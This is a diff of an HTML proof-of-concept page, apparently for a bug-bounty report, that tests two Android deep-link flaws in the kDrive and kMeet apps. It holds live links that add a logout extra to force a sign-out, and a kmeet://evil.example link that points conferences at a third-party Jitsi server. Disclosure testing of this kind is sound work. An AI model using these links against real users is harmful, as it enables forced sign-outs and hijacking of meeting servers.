@@ -1,51 +1,104 @@
 <!DOCTYPE html>
-<html lang="id">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>kDrive / kMeet deep-link test (perangkat &amp; akun sendiri)</title>
+<title>kDrive / kMeet deep-link PoC (authorized, own device &amp; account)</title>
 <style>
- body{font-family:-apple-system,system-ui,sans-serif;margin:0;padding:18px;line-height:1.45;max-width:720px}
- h1{font-size:19px} h2{font-size:16px;margin-top:26px;border-top:1px solid #ddd;padding-top:14px}
+ body{font-family:-apple-system,system-ui,sans-serif;margin:0;padding:18px;line-height:1.5;max-width:760px;color:#111}
+ h1{font-size:20px;margin-bottom:4px} h2{font-size:16px;margin-top:28px;border-top:1px solid #ddd;padding-top:14px}
+ h3{font-size:14px;margin:18px 0 6px}
  .link{display:block;padding:14px 16px;margin:10px 0;border-radius:10px;text-decoration:none;font-weight:600;color:#fff;background:#0b6bcb}
  .link.control{background:#6b7280}.link.warn{background:#b91c1c}
  code{background:#f3f4f6;padding:2px 5px;border-radius:4px;word-break:break-all;font-size:12px}
+ pre{background:#f8f8f8;border:1px solid #e5e7eb;border-radius:8px;padding:10px;overflow-x:auto;font-size:12px}
  .note{background:#fffbeb;border:1px solid #fcd34d;padding:10px 12px;border-radius:8px;font-size:14px}
+ .muted{font-size:13px;color:#444}
  input{font-size:16px;padding:10px;width:100%;box-sizing:border-box;margin:6px 0;border:1px solid #bbb;border-radius:8px}
- ol{padding-left:20px} .small{font-size:13px;color:#444}
+ table{border-collapse:collapse;width:100%;font-size:13px;margin:8px 0}
+ th,td{border:1px solid #ddd;padding:6px 8px;text-align:left;vertical-align:top}
+ ol,ul{padding-left:22px}
 </style>
 </head>
 <body>
-<h1>Deep-link test &mdash; kDrive (A1) &amp; kMeet (A2)</h1>
-<p class="note">Hanya untuk perangkat &amp; akun milik sendiri. <b>Jangan menempel URL berisi data sensitif</b> — ID akun sebaiknya tidak dipublikasikan. Pakai akun uji.</p>
 
-<h2>A1 &mdash; kDrive</h2>
-<p class="small">Tempel URL kSuite/kDrive milikmu dari browser (setelah login). Bentuknya:
-<code>https://ksuite.infomaniak.com/&lt;tenant&gt;/kdrive/app/drive/&lt;driveId&gt;/files/&lt;id&gt;</code></p>
+<h1>kDrive / kMeet deep-link PoC</h1>
+<p class="muted">Authorized security testing only &mdash; own test device and own test account. Do not use against other users.</p>
 
-<input id="srcUrl" placeholder="https://ksuite.infomaniak.com/…/kdrive/app/drive/<driveId>/files/<id>">
+<h2>1. Android kDrive &mdash; forced sign-out via deep-link extra <code>logout_current_user_tag</code></h2>
 
-<p class="small" id="parsed">-</p>
+<h3>Context</h3>
+<p class="muted">
+<code>LaunchActivity</code> is exported and handles <code>VIEW</code> + <code>BROWSABLE</code> intents for
+<code>https://kdrive.infomaniak.com</code> and <code>https://ksuite.infomaniak.com</code>.
+In <code>onCreate()</code>, before handling the deep link, the app reads a boolean extra from the incoming intent
+and signs the current user out when it is <code>true</code>. Because any web page can deliver such an intent,
+one tap on a link in a browser is enough to sign the user out (and to revoke the OAuth token server-side).
+</p>
 
-<a id="l1" class="link control" href="#">1) CONTROL &mdash; deeplink valid, tanpa extra (harus TIDAK logout)</a>
-<a id="l2" class="link control" href="#">2) TEST-A &mdash; extra ada, nilai FALSE (harus TIDAK logout)</a>
-<a id="l3" class="link warn" href="#">3) TEST-B &mdash; extra ada, nilai TRUE (kalau bug: LOGOUT)</a>
+<pre>// LaunchActivity.kt (onCreate, simplified)
+logoutCurrentUserIfNeeded()   // reads intent.extras.getBoolean("logout_current_user_tag")
+handleLaunchArgs()            // deep link handling happens only afterwards</pre>
 
-<p class="small" id="status">Tempel URL untuk mengaktifkan link.</p>
-
-<h2>A2 &mdash; kMeet</h2>
-<p class="small">Nama room jangan berpola kode room (<code>123-4567-890</code> / 10 digit).</p>
-<a class="link control" href="kmeet://kmeet.infomaniak.com/testroom">CONTROL &mdash; kmeet://kmeet.infomaniak.com/testroom</a>
-<a class="link warn" href="kmeet://evil.example/testroom">TEST &mdash; kmeet://evil.example/testroom (host asing)</a>
-<p class="small">Bukti kuat A2: pakai host sendiri yang mencatat request (cloudflared/ngrok + <code>python -m http.server</code>), lalu cek log <code>GET /config.js</code>.</p>
-
-<h2>Cara pakai</h2>
+<h3>Test procedure</h3>
 <ol>
- <li>Login dulu di app kDrive (akun uji).</li>
- <li>Tempel URL kSuite milikmu di kolom atas.</li>
- <li>Tap 1&rarr;2&rarr;3, catat tiap hasil: masuk app / nyangkut / logout.</li>
- <li>Screenshot tiap langkah (tanpa email/token).</li>
+  <li>Install the kDrive Android app and sign in with a <b>test account</b>.</li>
+  <li>Paste your own kSuite/kDrive URL below (from the web app URL bar, after signing in).</li>
+  <li>Open this page in <b>Chrome</b>, then tap link 1, 2 and 3 in order. Note the result after each tap.</li>
 </ol>
+
+<p class="muted">Example URL shape: <code>https://ksuite.infomaniak.com/&lt;tenant&gt;/kdrive/app/drive/&lt;driveId&gt;/files/&lt;id&gt;</code></p>
+
+<input id="srcUrl" placeholder="https://ksuite.infomaniak.com/.../kdrive/app/drive/<driveId>/files/<id>">
+
+<p class="muted" id="parsed">&mdash;</p>
+
+<a id="l1" class="link control" href="#">1) CONTROL &mdash; valid deep link, no extra &rarr; app opens, user stays signed in</a>
+<a id="l2" class="link control" href="#">2) TEST A &mdash; same link + logout_current_user_tag=false &rarr; user stays signed in</a>
+<a id="l3" class="link warn" href="#">3) TEST B &mdash; same link + logout_current_user_tag=true &rarr; user is signed out</a>
+
+<p class="muted" id="status">Paste your URL to activate the links.</p>
+
+<h3>Expected observation</h3>
+<table>
+  <tr><th>Step</th><th>Behaviour</th></tr>
+  <tr><td>1 &mdash; CONTROL</td><td>App opens the target folder; the account stays signed in.</td></tr>
+  <tr><td>2 &mdash; TEST A (false)</td><td>Same as CONTROL: account stays signed in.</td></tr>
+  <tr><td>3 &mdash; TEST B (true)</td><td>App signs the user out immediately; the sign-in screen is shown.</td></tr>
+</table>
+<p class="muted">Steps 2 and 3 differ only in the boolean value, which isolates the extra as the trigger.</p>
+
+<h2>2. Android kMeet &mdash; Jitsi server taken from an unvalidated kmeet:// host</h2>
+
+<p class="muted">
+The manifest declares a <code>BROWSABLE</code> intent-filter with <code>&lt;data android:scheme="kmeet" /&gt;</code>
+and <b>no</b> <code>android:host</code>. The host of the incoming URI is then used as the Jitsi server URL.
+</p>
+
+<pre>// MainActivity.kt
+serverURL = URL("https://${uri.host}/")     // no allow-list
+JitsiMeetConferenceOptions...setServerURL(serverURL)</pre>
+
+<a class="link control" href="kmeet://kmeet.infomaniak.com/testroom">CONTROL &mdash; kmeet://kmeet.infomaniak.com/testroom</a>
+<a class="link warn" href="kmeet://evil.example/testroom">TEST &mdash; kmeet://evil.example/testroom (third-party host)</a>
+
+<p class="muted">
+For conclusive evidence, replace <code>evil.example</code> with a host under your control that logs incoming requests
+(cloudflared tunnel / ngrok in front of a local HTTP server). The Jitsi SDK will request
+<code>/config.js</code>, <code>/external_api.js</code> and conference resources from that host, proving that the
+selected server is actually used. Use a room name that is <b>not</b> a room code
+(<code>\d{3}-\d{4}-\d{3}</code> / 10 digits) &mdash; a room code makes the app overwrite the server URL with the value
+returned by Infomaniak's API.
+</p>
+
+<h2>3. Notes</h2>
+<ul class="muted">
+  <li>Vulnerable component (A1): <code>com.infomaniak.drive/.ui.LaunchActivity</code>.</li>
+  <li>No user credentials or tokens are exposed to the attacker; the impact is a forced sign-out, and locally cached
+      app data is cleared when the signed-out account was the last one.</li>
+  <li>Both tests are performed on the researcher's own device with a throw-away account; no traffic is sent to
+      Infomaniak servers other than what the mobile app itself performs during normal use.</li>
+</ul>
 
 <script>
 function parseSrc(v) {
@@ -66,12 +119,12 @@ function refresh() {
   var v = document.getElementById('srcUrl').value;
   var p = parseSrc(v);
   var st = document.getElementById('status'), pd = document.getElementById('parsed');
-  if (!p) { st.textContent = 'URL belum dikenali (butuh pola /app/drive/<angka>/files/<angka>).'; pd.textContent = '-'; return; }
+  if (!p) { st.textContent = 'URL not recognised (expected /app/drive/<number>/files/<number>).'; pd.textContent = '\u2014'; return; }
   document.getElementById('l1').href = mk(p, null);
   document.getElementById('l2').href = mk(p, 'false');
   document.getElementById('l3').href = mk(p, 'true');
   pd.textContent = 'host=' + p.host + '  driveId=' + p.driveId + '  itemId=' + p.itemId;
-  st.textContent = 'Link aktif.';
+  st.textContent = 'Links active.';
 }
 document.getElementById('srcUrl').addEventListener('input', refresh);
 refresh();
